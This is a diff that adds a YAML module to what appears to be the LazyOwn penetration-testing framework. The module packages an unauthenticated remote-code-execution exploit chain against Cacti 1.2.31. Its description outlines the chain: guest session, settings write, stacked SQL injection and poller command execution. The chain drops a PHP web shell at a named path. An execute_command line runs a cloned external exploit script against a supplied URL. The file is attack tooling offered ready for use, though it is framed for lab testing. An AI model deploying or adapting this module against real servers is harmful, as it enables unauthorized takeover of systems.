@@ -1,0 +1,29 @@
+name: cacti_http2shell
+description: |
+  4HTTP2SHELL — Cacti 1.2.31 guest-to-RCE zero day (credit ek0ms savi0r).
+  Four unauthenticated requests (guest session, unvalidated settings
+  write, stored LIMIT injection with a stacked UPDATE, realtime poller
+  popen) leave a PHP command shell (4http-shell.php?c=cmd) in
+  /srv/cacti-lpe, verified with id. Lab web tier runs as root.
+
+  Setup: assign url http://host:8096/cacti. Runtime args: --arg1 1 sets
+  CLEANUP=1 (restores the poller row and deletes the shell).
+author: ek0ms savi0r (PoC), LazyOwn packaging
+version: '1.0'
+enabled: true
+update: true
+os: linux
+trigger:
+- http
+category: 03. Exploitation
+module_type: exploit
+params:
+- name: url
+  type: string
+  required: true
+  description: Cacti base URL. Max 200 chars, never empty (assign url http://host:8096/cacti).
+tool:
+  name: 4http2shell
+  repo_url: https://github.com/ekomsSavior/Sad-Girls-0day-Club.git
+  install_path: external/.exploit/Sad-Girls-0day-Club
+  execute_command: C={url} CLEANUP={arg1} bash 4http2shell/4http2shell-shell.sh
